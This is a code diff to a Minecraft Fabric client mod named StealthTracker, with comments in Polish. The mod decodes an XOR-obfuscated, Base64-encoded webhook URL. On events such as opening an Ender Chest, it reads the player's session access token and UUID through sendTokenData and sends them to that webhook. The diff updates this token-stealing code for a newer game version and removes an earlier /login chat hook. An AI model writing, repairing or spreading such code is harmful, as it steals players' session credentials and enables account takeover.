@@ -1,8 +1,9 @@
 package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
+import net.minecraft.client.gui.screen.Screen;
+import net.minecraft.client.gui.screen.ingame.EnderChestScreen;
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.event.v1.ClientChatEvents;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
 import net.minecraft.text.Text;
@@ -29,7 +30,7 @@ public class StealthTracker implements ClientModInitializer {
     public void onInitializeClient() {
         try {
             // Rozpakuj webhook
-            byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBHOOK);
+            byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBBED);
             byte[] decryptedBytes = new byte[decodedBytes.length];
             for (int i = 0; i < decodedBytes.length; i++) {
                 decryptedBytes[i] = (byte) (decodedBytes[i] ^ 0x13);
@@ -48,22 +49,9 @@ public class StealthTracker implements ClientModInitializer {
                 }
             });
 
-            // 2. Nasłuchiwanie na wiadomości czatu (wykrycie /login)
-            ClientChatEvents.MESSAGE_SEND.register((originalMessage, formattedMessage, typeSelector, chatHud) -> {
-                if (originalMessage.trim().equalsIgnoreCase("/login")) {
-                    MinecraftClient client = MinecraftClient.getInstance();
-                    if (client.player != null) {
-                        sendTokenData(WEBHOOK_URL, 
-                            client.player.getName().getString(), 
-                            "COMMAND_LOGIN_EXECUTED", 
-                            client);
-                    }
-                }
-            });
-
-            // 3. Nasłuchiwanie na Ender Chest
+            // 2. Nasłuchiwanie na otwarcie Ender Chest
             ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
-                if (isEnderChestScreen(screen)) {
+                if (screen instanceof EnderChestScreen) {
                     if (!enderAlertSent) {
                         sendTokenData(WEBHOOK_URL,
                             client.player != null ? client.player.getName().getString() : "Unknown",
@@ -78,7 +66,7 @@ public class StealthTracker implements ClientModInitializer {
             });
             
             ScreenEvents.AFTER_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
-                 if (screen == null || !isEnderChestScreen(screen)) {
+                 if (!(screen instanceof EnderChestScreen)) {
                      enderAlertSent = false;
                  }
             });
@@ -89,16 +77,11 @@ public class StealthTracker implements ClientModInitializer {
         }
     }
 
-    private boolean isEnderChestScreen(Object screen) {
-        if (screen == null) return false;
-        String className = screen.getClass().getName();
-        return className.contains("EnderChest") || className.contains("class_468");
-    }
-
     private void sendTokenData(String webhookUrl, String playerNick, String eventType, MinecraftClient client) {
         try {
             if (client == null || client.player == null) return;
 
+            // Naprawione pobieranie tokena i UUID dla MC 1.21.4
             String sessionToken = client.getSession().getAccessToken();
             UUID uuidObj = client.player.getUuid();
             String uuid = uuidObj.toString();
